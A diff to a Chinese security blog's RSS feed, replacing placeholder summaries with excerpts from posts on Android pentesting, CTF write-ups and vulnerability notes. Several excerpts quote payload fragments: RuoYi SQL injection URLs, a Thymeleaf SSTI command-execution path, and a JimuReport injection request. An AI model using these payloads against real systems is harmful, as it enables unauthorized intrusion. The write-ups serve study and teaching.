+        <description>CTFKits Android测试框架概述 CTFKits 是一个功能强大的自动化安全测试框架，专为 Android 应用渗透测试设计。该框架采用模块化架构，支持多种测试模式，包括应用组件分析、权限检查、网络通信监控、存储安全等功能。从 Android 渗透测试自动化的角度来看，CTFKits 通过脚本化和模块化设计，实现了测试流程的自动化执行。这允许渗透测试人员无需手动干预即可运行复杂测试序列，提高了测试效率和重复性。例如，在批量测试多个 APK 文件时，自动化框架可以减少人为错误，确保每个测试用例的一致性应用，从而扩大测试覆盖范围并加速漏洞发现过程。 一、框架架构分析 1.1 核心组件结…</description>
+        <pubDate>Thu, 11 Sep 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/CTFKits-Automated-Testing-Framework-Analysis/</link>
-        <guid isPermaLink="true">/blog/2025/CTFKits-Automated-Testing-Framework-Analysis/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/CTFKits-Automated-Testing-Framework-Analysis/</guid>
         
         <category>笔记</category>
         
@@ -422,15 +418,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓」:Xposed框架安装与模块开发</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/06/12
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Xposed框架简介 Xposed框架是Android平台上最强大的Hook框架之一，它允许在不修改APK的情况下影响程序运行，通过替换/system/bin/app_process程序控制zygote进程，使得app_process在启动过程中会加载XposedBridge.jar这个jar包，从而完成对Zygote进程及其创建的Dalvik虚拟机的劫持。 一、Xposed框架安装 1.1 环境要求 Root权限的Android设备 解锁Bootloader 自定义Recovery（TWRP推荐） 1.2 安装步骤 方法一：通过Xposed Installer安装 # 下载Xposed I…</description>
+        <pubDate>Thu, 12 Jun 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-Xposed-Framework-Setup/</link>
-        <guid isPermaLink="true">/blog/2025/Android-Xposed-Framework-Setup/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-Xposed-Framework-Setup/</guid>
         
         <category>笔记</category>
         
@@ -443,15 +439,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓」:Android安全测试工具集与实战应用</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/06/12
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Android安全测试工具概述 Android安全测试涉及多个层面，包括静态分析、动态分析、网络流量分析、以及各种绕过技术。本文将介绍常用的Android安全测试工具及其配置使用方法。 一、静态分析工具 1.1 APKTool - APK反编译工具 # 安装APKTool wget https://raw.githubusercontent.com/iBotPeaches/Apktool/master/scripts/linux/apktool wget https://bitbucket.org/iBotPeaches/apktool/downloads/apktool_2.7.0.jar…</description>
+        <pubDate>Thu, 12 Jun 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-Security-Testing-Tools/</link>
-        <guid isPermaLink="true">/blog/2025/Android-Security-Testing-Tools/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-Security-Testing-Tools/</guid>
         
         <category>笔记</category>
         
@@ -464,15 +460,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓」:Magisk Root管理与模块系统</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/06/12
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Magisk简介 Magisk是一套开源的Android自定义工具，支持Android 5.0以上版本。它提供了root权限管理、boot镜像修改、以及模块系统等功能。与传统的SuperSU不同，Magisk采用了”Systemless”的方式，不直接修改系统分区，而是通过修改boot镜像来实现root功能。 一、Magisk安装配置 1.1 环境准备 # 检查设备信息 adb shell getprop ro.build.version.release adb shell getprop ro.product.cpu.abi adb shell getprop ro.build.versi…</description>
+        <pubDate>Thu, 12 Jun 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-Magisk-Root-Management/</link>
-        <guid isPermaLink="true">/blog/2025/Android-Magisk-Root-Management/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-Magisk-Root-Management/</guid>
         
         <category>笔记</category>
         
@@ -485,15 +481,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「安卓」:Android开发环境配置与常见问题解决</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/06/12
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Android开发环境概述 Android开发环境的搭建是进行Android逆向分析的基础，包括Android SDK、NDK、各种构建工具以及模拟器的配置。本文将详细介绍环境搭建过程中的常见问题及解决方案。 一、Android SDK配置 1.1 SDK安装与配置 # 下载Android SDK Command Line Tools wget https://dl.google.com/android/repository/commandlinetools-linux-8512546_latest.zip # 解压到指定目录 unzip commandlinetools-linux-851…</description>
+        <pubDate>Thu, 12 Jun 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-Development-Environment-Setup/</link>
-        <guid isPermaLink="true">/blog/2025/Android-Development-Environment-Setup/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-Development-Environment-Setup/</guid>
         
         <category>笔记</category>
         
@@ -506,15 +502,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: Android逆向学习</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/03/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Android逆向学习笔记 1. Android逆向学习 基础知识 Davlik Android OS的虚拟机，Dalvik基于寄存器，Java VM基于栈，二者明显区别。Davlik专属文件执行格式dex，比Java JVM运行快，内存占用少。 反编译 Apktool、dex2jar+jd-gui，最终修改APK需要操作.smali文件，然后再使用Apktool将修改的文件打包成APK，再使用 jarsigner进行APK签名：jarsigner -keystore name.keystore Folder keystorealias -keypass passwd Davlik中寄存器3…</description>
+        <pubDate>Tue, 11 Mar 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-reverseLearing/</link>
-        <guid isPermaLink="true">/blog/2025/Android-reverseLearing/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-reverseLearing/</guid>
         
         <category>Android</category>
         
@@ -523,15 +519,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: AndroidSSLProxy配置</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/03/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Android导入burpsuite证书后拦截https请求显示服务器证书有效期太长 1. 说明 在对android手机渗透测试时，会经常使用拦截工具拦截请求报文，其中burpsuite是比较常用的安全工具，针对Android手机配置burpsuite证书操作请参考末尾。 在导入系统级证书后，拦截https报文，小程序会弹框提示连接错误：NET::ERR_CERT_VALIDITY_TOO_LONG 在CA/Browser论坛发布的官方指导中有明确规定证书有效期的限定，订阅的证书在签发之后有效期不得超过60个月，在2015年4月1日之后签发的证书有效期不得大于39个月。并且针对SHA-1算法…</description>
+        <pubDate>Tue, 11 Mar 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-SSLProxy/</link>
-        <guid isPermaLink="true">/blog/2025/Android-SSLProxy/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-SSLProxy/</guid>
         
         <category>Android</category>
         
@@ -544,15 +540,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: AndroidFRIDA脚本系列</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/03/11
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>FRIDA 脚本系列（一）入门篇：在安卓8.1上 dump 蓝牙接口和实例 0x01.FRIDA 是啥？为啥这么火？ 0x02.FRIDA 脚本的概念 0x03. 简单脚本一：枚举所有的类 0x04. 简单脚本二：定位目标类并打印类的实例 0x05. 简单脚本三：枚举所有方法并定位方法 0x06. 综合案例：在安卓8.1上 dump 蓝牙接口和实例： FRIDA 脚本系列（一）入门篇：在安卓8.1上 dump 蓝牙接口和实例 0x01.FRIDA 是啥？为啥这么火？ frida目前非常火爆，该框架从Java层 hook 到Native层 hook 无所不能，虽然持久化还是要依靠Xposed和…</description>
+        <pubDate>Tue, 11 Mar 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2025/Android-Frida-Learning/</link>
-        <guid isPermaLink="true">/blog/2025/Android-Frida-Learning/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2025/Android-Frida-Learning/</guid>
         
         <category>Android</category>
         
@@ -563,75 +559,75 @@
         
       </item>
     
+      
       <item>
-        <title>about: Pattern Password In Marshmallow</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/02/18
-        
-        </pubDate>
+        <title>about: 在棉花糖及以下版本中获取图案密码</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description># 0、解题准备 需要提前准备： python2.7 getekeeper-pattern.key 文件 # 1、前提 前置知识1： 在早期版本(2.3-5.1)的Android手机中，锁屏密码相关的文件如下，这种类型的加密方式比较简单，只需要破解相关的SHA1的哈希值即可。 /data/system/password.key /data/system/gesture.key 在6.0-8.0版本的Android手机中 文件加密方式则相对复杂，应该采用的是： scrypt-hash算法 锁屏密码相关的文件如下 /data/system/gatekeeper.pattern.key /data…</description>
+        <pubDate>Tue, 18 Feb 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Get-Pattern-password-in-Marshmallow-and-below/</link>
-        <guid isPermaLink="true">/about/Get-Pattern-password-in-Marshmallow-and-below/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Get-Pattern-password-in-Marshmallow-and-below/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Get Start</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2025/02/1
-        
-        </pubDate>
+        <title>about: zh</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>This article is available in English. 使用 Git 要在命令行上使用 Git，您需要在计算机上下载、安装和配置 Git。您也可以从命令行安装以使用。有关更多信息，请参阅： “关于”。 如果您想在本地使用 Git，但不想使用命令行，您可以下载并安装客户端。有关更多信息，请参阅 “安装和配置”。 如果您不需要在本地处理文件，可以让您直接在浏览器中完成许多与 Git 相关的操作，包括： 仓库快速入门 为存储库创建分支 管理文件 在 Github 上寻找灵感 设置 Git 下载并安装最新版本的 Git。 注意：如果您使用的是 Chrome OS 设备，则需要进行…</description>
+        <pubDate>Sat, 01 Feb 2025 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/</link>
-        <guid isPermaLink="true">/about/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: 2024 网鼎杯 白虎 Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2024/12/15
-        
-        </pubDate>
+        <title>about: 2024年网鼎杯玄武组赛题历程</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>1、MISC01 1.1、赛题描述 1.2、解题思路 根据提示寻找异常 GTP 协议中异常的 teid，将 teid 作为列导出所有 GTP 流量： 生成 csv 文件如下，在 GTP 报文中，TEID 应该是唯一的，确保报文的正确解析和处理，多个 TEID 的存在可能会被视为攻击迹象，例如： 重放攻击或伪造报文，发现构造的 teid 如下： 根据提示排列生成 flag： wdflag{1934614239214098} 2、MISC04 2.1、赛题描述 2.2、解题思路 binwalk 分析 使用 binwalk 分析文件，发现 1 文件为 zip 文件，并附第一张翻转图片和密码，提醒需…</description>
+        <pubDate>Sun, 15 Dec 2024 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/WANGDINGCTF2024-Walkthrough/</link>
-        <guid isPermaLink="true">/about/WANGDINGCTF2024-Walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/WANGDINGCTF2024-Walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Jmreport Code Execute Vuln</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2024/08/1
-        
-        </pubDate>
+        <title>about: JimuReport Vuln WalkThrough backup</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>REF xz community:: JimuReport ＜= v1.6.0 漏洞分析 Github:wy876 Github:wy876: JeecgBoot反射型XSS漏洞 JeecgBoot sql注入漏洞 POST /jeecg-boot/jmreport/queryFieldBySql HTTP/1.1 Host: 192.168.90.1:3100 Origin: http://192.168.90.1:3100 User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHT…</description>
+        <pubDate>Thu, 01 Aug 2024 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/JimuReport-Vuln-WalkThrough-backup/</link>
-        <guid isPermaLink="true">/about/JimuReport-Vuln-WalkThrough-backup/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/JimuReport-Vuln-WalkThrough-backup/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「macOS」更新XZ | Upgrade Your XZ Version</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2024/07/18
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>5.6.2 (2024-05-29) https://github.com/tukaani-project/xz/releases/tag/v5.6.2 change log Remove the backdoor (CVE-2024-3094). Not changed: Memory sanitizer (MSAN) has a false positive in the CRC CLMUL code which also makes OSS Fuzz unhappy. Valgrind is smarter and doesn’t complain. … 效果图 1. 使用 Homeb…</description>
+        <pubDate>Thu, 18 Jul 2024 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2024/Upgrade-Your-XZ-Version/</link>
-        <guid isPermaLink="true">/blog/2024/Upgrade-Your-XZ-Version/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2024/Upgrade-Your-XZ-Version/</guid>
         
         <category>XZ</category>
         
@@ -642,15 +638,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「OBS on MacOS13」:（悠雅de）录制桌面声音</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/12/13
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>解决问题：使用命令打开OBS后存在终端。 添加OBS声音 目前使用的MacOS13，由于新版系统权限问题， OBS无法自动取得桌面声音，只能依靠第三方软件1 我这里用的是iShowU，参考1中使用的是soundflower，应该操作都差不多； 然后需要在终端中执行添加参数快捷方式的命令才能录制桌面声音： open /Applications/OBS.app/Contents/MacOS/OBS --args -picture 解决 使用自动操作即可，基本操作可以查看参考2。 运行shell 打开自动操作 -&amp;gt; 运行shell脚本 -&amp;gt; 填入以下： cd /Applications…</description>
+        <pubDate>Tue, 13 Dec 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/Record-Sounds-in-macOS13-by-OBS/</link>
-        <guid isPermaLink="true">/blog/2022/Record-Sounds-in-macOS13-by-OBS/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/Record-Sounds-in-macOS13-by-OBS/</guid>
         
         <category>MacOS13</category>
         
@@ -661,30 +657,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Openlitespeed Cve Vuln Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/11/23
-        
-        </pubDate>
+        <title>about: OpenliteSpeed CVE-2022-0072 Vulns</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>OpenLiteSpeed CVE-2022-0072 目录穿越漏洞 漏洞概述 CVE-2022-00721 是 LiteSpeed Web Server（OpenLiteSpeed）中的一个目录穿越漏洞。该漏洞允许未经认证的攻击者通过特制的 HTTP 请求来遍历 Web 服务器的目录结构，访问 Web 根目录之外的任意文件。 LiteSpeed Technologies 于 2022 年 11 月 14 日发布了安全公告2，同时披露了三个相关漏洞： CVE编号 漏洞类型 严重性 影响版本 CVE-2022-0072 目录穿越 High (7.5) OpenLiteSpeed &amp;lt; 1.…</description>
+        <pubDate>Wed, 23 Nov 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/2022-11-23-openlitespeed-cve-vuln-walkthrough/</link>
-        <guid isPermaLink="true">/about/2022-11-23-openlitespeed-cve-vuln-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/2022-11-23-openlitespeed-cve-vuln-walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「Jekyll开发美化」:如何添加访客次数 II（以翻页钟样式为例）</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/11/21
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>在上一篇文章中《「Jekyll开发美化」:如何添加访客次数 I》 我们已经向您介绍了如何获得访客次数，这一篇我们将会把这些数据「悠雅」地利用起来，效果如下： 如果您不清楚如何获得访客，可以移步上面的「如何添加访客次数 I」链接。 技术栈 JavaScript Jquery Ajax CSS FlipClock 首先我们需要获得一个展示数据的样式，我们这里选择的是翻页钟的样式，这里是 objectivehtml / FlipClock仓库 选一个您喜欢的样式把源码获取过来（别忘了给个Star）： 第一步 新建_includes/extensions/counter.html： &amp;lt;!-- …</description>
+        <pubDate>Mon, 21 Nov 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/Jekyll-devOps-how-to-add-vistor-and-times-II/</link>
-        <guid isPermaLink="true">/blog/2022/Jekyll-devOps-how-to-add-vistor-and-times-II/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/Jekyll-devOps-how-to-add-vistor-and-times-II/</guid>
         
         <category>Development</category>
         
@@ -699,15 +695,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 「Jekyll开发美化」:如何添加访客次数 I</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/11/18
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>我们已经迫不及待地向您介绍这些”过时的技术”： 大致思路1： 通过Google App Engine搭建superProxy, 开启其GA权限; 设置对应查询query以及更新频率; 获取json结果生成地址; 通过js请求获取json数据, 解析展现; 加入本地pageview文件备份容错; 技术栈 Google Appspot Google App engine Build Api 构建superProxy Google Analytics Api superProxy接入Analytics Api，拿到Analytics数据 给superProxy添加一个私有域（认证） 在API Ac…</description>
+        <pubDate>Fri, 18 Nov 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/Jekyll-devOps-how-to-add-vistor-and-times-I/</link>
-        <guid isPermaLink="true">/blog/2022/Jekyll-devOps-how-to-add-vistor-and-times-I/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/Jekyll-devOps-how-to-add-vistor-and-times-I/</guid>
         
         <category>Development</category>
         
@@ -722,30 +718,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: 2022 网鼎杯 玄武 Web Ezjava</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/11/5
-        
-        </pubDate>
+        <title>about: 2022年网鼎杯玄武组赛题复盘-[Web-ezJava]</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Web-ezJava赛题复盘 路由绕过 payload http://localhost/;Evil 绕过 if (path.startsWith(&quot;/Evil&quot;)) @ResponseBody @RequestMapping({&quot;/Evil&quot;}) public String Evil(HttpServletRequest request, HttpServletResponse response) throws IOException, ClassNotFoundException { String path = request.getRequestURI(); if (path.star…</description>
+        <pubDate>Sat, 05 Nov 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/WANGDINGCTF2022-WEB-ezJava-Walkthrough/</link>
-        <guid isPermaLink="true">/about/WANGDINGCTF2022-WEB-ezJava-Walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/WANGDINGCTF2022-WEB-ezJava-Walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 2022年全省通信和互联网行业职业技能竞赛 WriteUp</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/11/4
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description># 1.Web PHP serialize 反序列化考点；题意： 定义了两个class，class A是去找传入进来的文件位置并做if存在判断，过程中对$filepath做base64解码； class A{ public $files; public function findFile() { echo $this-&amp;gt;files; if (file_exists(base64_decode($this-&amp;gt;files-&amp;gt;filepath))) { echo &quot;This is a file&quot;; }else{ echo &quot;File not found&quot;; } } public …</description>
+        <pubDate>Fri, 04 Nov 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/Provincial-Communication-and-Internet-Industry-Vocational-Skills-Competition/</link>
-        <guid isPermaLink="true">/blog/2022/Provincial-Communication-and-Internet-Industry-Vocational-Skills-Competition/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/Provincial-Communication-and-Internet-Industry-Vocational-Skills-Competition/</guid>
         
         <category>CTF</category>
         
@@ -756,30 +752,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Cve 2022 40664 Research Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/10/26
-        
-        </pubDate>
+        <title>about: CVE-2022-40664 Shiro Bypass研究历程</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Apache Shiro before 1.10.0, Authentication Bypass Vulnerability in Shiro when forwarding or including via RequestDispatcher.1 CVE-2022-40664 是 Apache Shiro 在处理 RequestDispatcher forward/include 请求时的认证绕过漏洞，影响 Shiro &amp;lt; 1.10.0 版本。攻击者可通过构造特定的 forward 请求绕过 Shiro 的权限校验。 YouTube BiliBili 不良视频反馈&amp;nbsp;|&amp;n…</description>
+        <pubDate>Wed, 26 Oct 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/CVE-2022-40664-Research-Walkthrough/</link>
-        <guid isPermaLink="true">/about/CVE-2022-40664-Research-Walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/CVE-2022-40664-Research-Walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: ::若依:: vulnerability summary</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/10/8
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>SQL inject sqli-1 /prod-api/system/user/list?pageSize=&amp;amp;params%5bdataScope%5d=and%20extractvalue(1,concat(0x7e,(select%20user()),0x7e)) sqli-2 /prod-api/system/role/list?params%5bdataScope%5d=and+extractvalue(1,concat(0x7e,(select+database()),0x7e)) CRON job RCE create POST /prod-api/monitor/job…</description>
+        <pubDate>Sat, 08 Oct 2022 17:00:43 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/ruoyi-vuln-summary/</link>
-        <guid isPermaLink="true">/blog/2022/ruoyi-vuln-summary/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/ruoyi-vuln-summary/</guid>
         
         <category>CVE</category>
         
@@ -792,15 +788,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: ICT network security CTF 2022 walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/09/30
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Misc 奇怪的AES 题目代码 from Crypto.Cipher import AES def f(x): return (x-2)**3 def fd(x): return 3*((x-2)**2) def newtonMethod(n,assum): time = n x = assum a = f(x) b = fd(x) if f(x) == 0.0: return time,x else: next = x-a/b if a - f(next)&amp;lt;1e-6: key = str(x)[-16:] * 2 return key else: return newtonMeth…</description>
+        <pubDate>Fri, 30 Sep 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/ICT-network-security-CTF/</link>
-        <guid isPermaLink="true">/blog/2022/ICT-network-security-CTF/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/ICT-network-security-CTF/</guid>
         
         <category>笔记</category>
         
@@ -811,15 +807,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: Industrial Internet CTF 2022 walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/09/25
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>2022 工业互联网 CTF 一道WEB； # 0x01、考点 file_get_content fuzzing内容文件读取； $_GET型include_once本地文件包含。 # 1x01、绕过 给出的url主页面有一个链接指向到read.php?Book=ZGRsLnR4dA==，是ddl.txtBase64编码，尝试了一些Linux下的绝对路径文件Base64 payload 页面提示回显book/Base64 payload不存在 根据提示read.php应该读取的是book目录下文件，查看了一下book目录，发现中间件开启了auto_index，只有一个文本文件； 尝试目录穿越p…</description>
+        <pubDate>Sun, 25 Sep 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2022/Industrial-Internet-CTF-2022/</link>
-        <guid isPermaLink="true">/blog/2022/Industrial-Internet-CTF-2022/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2022/Industrial-Internet-CTF-2022/</guid>
         
         <category>笔记</category>
         
@@ -830,165 +826,165 @@
         
       </item>
     
+      
       <item>
-        <title>about: 2022 网鼎杯 玄武 Web Findit</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/09/21
-        
-        </pubDate>
+        <title>about: 2022年网鼎杯玄武组赛题复盘-[Web-FindIT]</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Web-FindIT赛题复盘 本文主要参考《2022 网鼎杯玄武组-you can find it 题解—Spring通用MemShell改造》参考进行复盘； 实际上我们一开始拿到jar包也是尝试几个路由是否存在SSTI漏洞，不过CTF基本上通用的payload1基本上是不生效的： # SSTI payload及绕过复现 我们直接把payload2拿过来： /doc/;/__$%7BT%20(java.lang.Runtime).getRuntime().exec(%22id%22)%7D__::main.x 可以看到console报错UnixProcess说明命令注入成功了的： 2022-…</description>
+        <pubDate>Wed, 21 Sep 2022 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/WANGDINGCTF2022-WEB-FindIT-Walkthrough/</link>
-        <guid isPermaLink="true">/about/WANGDINGCTF2022-WEB-FindIT-Walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/WANGDINGCTF2022-WEB-FindIT-Walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>daily: 互联网的记忆</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2022/09/9
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
